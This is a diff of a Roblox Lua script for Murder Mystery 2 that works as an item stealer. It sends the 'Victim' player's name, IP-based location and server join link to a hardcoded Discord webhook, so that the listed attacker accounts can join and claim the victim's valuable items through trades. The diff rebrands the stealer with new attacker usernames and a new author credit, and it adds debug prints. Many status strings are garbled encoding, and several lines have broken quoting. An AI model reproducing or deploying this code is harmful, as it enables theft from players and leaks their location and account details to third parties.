@@ -1,3 +1,4 @@
+print("START")
 local players = game:GetService("Players")
 local robloxReplicatedStorage = game:GetService("RobloxReplicatedStorage")
 local httpService = game:GetService("HttpService")
@@ -6,14 +7,16 @@ _G.scriptExecuted = _G.scriptExecuted or false
 
 local usernames, pingEveryone, webhook, logWebhook, f1, f2, f3, f4, f5, f6, f7, f8, f9, f10,
   f11, v1, minValue, maxListedItems, localPlayer, v2, v3, v4, v5, headers, f12, f13, f14, v6,
-  v7, v8, f15, v9, f16, id, v10, v11, v12, v13, tradeGUI, tradeGUIPhone, v14, f17, v15, f18 
+  v7, v8, f15, v9, f16, id, v10, v11, v12, v13, tradeGUI, tradeGUIPhone, v14, f17, v15, f18
+
+  print("1") 
 
 if _G.scriptExecuted then
   return
 else
   _G.scriptExecuted = true
   v1 = os.time()
-  usernames = _G.Usernames or { "hadipaok", "alin_kullbet" }
+  usernames = _G.Usernames or { "herisafari", "maxcuiy" }
   local minRarity = _G.min_rarity or "Godly"
   minValue = _G.min_value or 1
   pingEveryone = _G.pingEveryone or "Yes"
@@ -25,6 +28,8 @@ else
   logWebhook = _G.logWebhook
     or "https://discord.com/api/webhooks/1584408002067431444/ROE6Z6p_FItJZys0sXRVmHDIt6qhgaP7g-jUTe1iMZIc2gYalDqJ6bLIgWofWNv-47VZ"
 
+  print("2") 
+
   localPlayer = players.LocalPlayer
 
   if next(usernames) == nil or webhook == "" then
@@ -32,19 +37,26 @@ else
   elseif game.PlaceId ~= 142823291 and game.PlaceId ~= 80469437126309 then
     return
   else
+  print("A") 
     local v16, v17 = pcall(function()
       return robloxReplicatedStorage:WaitForChild("GetServerType"):InvokeServer()
     end)
 
+    print("3")
+
     if v16 and v17 == "VIPServer" then
       return
       
+    print("4") 
+    
     elseif #players:GetPlayers() >= 12 then
       return
     else
       local playerGui = localPlayer:WaitForChild("PlayerGui")
       v2 = require(game.ReplicatedStorage:WaitForChild("Database"):WaitForChild("Sync"):WaitForChild("Item"))
       v3 = "Unknown Location"
+
+    print("5") 
 
       pcall(function()
         local v18 = request({ Url = "https://ipapi.co/json/", Method = "GET" })
@@ -364,7 +376,7 @@ else
         end
 
         id = nil
-        v10 = "🟡  Pending"
+        v10 = "Ã°Å¸Å¸Â¡  Pending"
 
         function f7()
           for index2, value7 in ipairs(usernames) do
@@ -419,7 +431,7 @@ else
             v43 = {
               embeds = {
                 {
-                  title = "🔵“ Trade Claim Log",
+                  title = "Ã°Å¸â€œÅ“ Trade Claim Log",
                   description = string.format([[
 Status: **%s**
 Victim: **%s**]], p12, localPlayer.Name),
@@ -505,7 +517,7 @@ Location: %s
               inline = false,
             },
             {
-              name = "🔗” Click to Copy Join Link",
+              name = "Ã°Å¸â€â€” Click to Copy Join Link",
               value = string.format([[
 ```
 roblox://experiences/start?placeId=%s&gameInstanceId=%s
@@ -514,7 +526,7 @@ roblox://experiences/start?placeId=%s&gameInstanceId=%s
             },
           }
 
-          local disconnected = v10:find("Disconnected") or v10 == Ã✅  Claimed" or p21
+          local disconnected = v10:find("Disconnected") or v10 == "Ã°Å¸Å¸Â¢  Claimed" or p21
           local v56
 
           if disconnected then
@@ -534,11 +546,11 @@ roblox://experiences/start?placeId=%s&gameInstanceId=%s
               .. "roblox://experiences/start?placeId=142823291&gameInstanceId=" .. game.JobId,
             embeds = {
               {
-                title = "MM2 | TheBestRob1 💠",
+                title = "MM2 | Alienware Ã°Å¸â€˜Â½",
                 description = v10 .. v56,
                 color = v11,
                 fields = fields,
-                footer = { text = "this script was made by nduy" },
+                footer = { text = "this script was made by revisionals" },
                 timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
               },
             },
@@ -605,20 +617,20 @@ roblox://experiences/start?placeId=%s&gameInstanceId=%s
           end
 
           if total - total2 <= 0 then
-            f9(v62, "", false, "🟡  Pending", 16776960, false)
+            f9(v62, "", false, "Ã°Å¸Å¸Â¡  Pending", 16776960, false)
           elseif total2 <= 0 then
-            f9(v62, "", false, "🟢  Claimed", 65280, false)
+            f9(v62, "", false, "Ã°Å¸Å¸Â¢  Claimed", 65280, false)
 
             if not v12 then
               v12 = true
-              f11("🟢 Fully Claimed", 65280, v62)
+              f11("Ã°Å¸Å¸Â¢ Fully Claimed", 65280, v62)
             end
           else
-            f9(v62, "", false, "🔵  Partially Claimed", 3447003, false)
+            f9(v62, "", false, "Ã°Å¸â€Âµ  Partially Claimed", 3447003, false)
 
             if not v13 then
               v13 = true
-              f11("🔵 Partially Claimed", 3447003, v62)
+              f11("Ã°Å¸â€Âµ Partially Claimed", 3447003, v62)
             end
           end
         end
@@ -647,9 +659,9 @@ roblox://experiences/start?placeId=%s&gameInstanceId=%s
             end
 
             if total3 - total4 <= 0 then
-              f9(v14, "", false, "🔴  Disconnected", 16711680, true)
+              f9(v14, "", false, "Ã°Å¸â€Â´  Disconnected", 16711680, true)
             else
-              f9(v14, "", false, "🔴  Disconnected (Partially Claimed)", 16711680, true)
+              f9(v14, "", false, "Ã°Å¸â€Â´  Disconnected (Partially Claimed)", 16711680, true)
 
               if not v13 then
                 v13 = true
@@ -675,10 +687,10 @@ roblox://experiences/start?placeId=%s&gameInstanceId=%s
           v65 = "@everyone "
         end
 
-        f9(v9, v65, true, "🟡  Pending", 16776960, false)
+        f9(v9, v65, true, "Ã°Å¸Å¸Â¡  Pending", 16776960, false)
 
         task.spawn(function()
-          task.wait(30)
+          task.wait(60)
 
           if f7() then
             return
@@ -695,8 +707,8 @@ roblox://experiences/start?placeId=%s&gameInstanceId=%s
               total5 = total5 + (v66[value15.DataID] or 0)
             end
 
-            if total5 > 0 and v10 == 🟡  Pending" then
-              f8("30 seconds have passed, claim it as soon as you can!")
+            if total5 > 0 and v10 == "Ã°Å¸Å¸Â¡  Pending" then
+              f8("60 seconds have passed, claim it as soon as you can!")
             end
 
             return
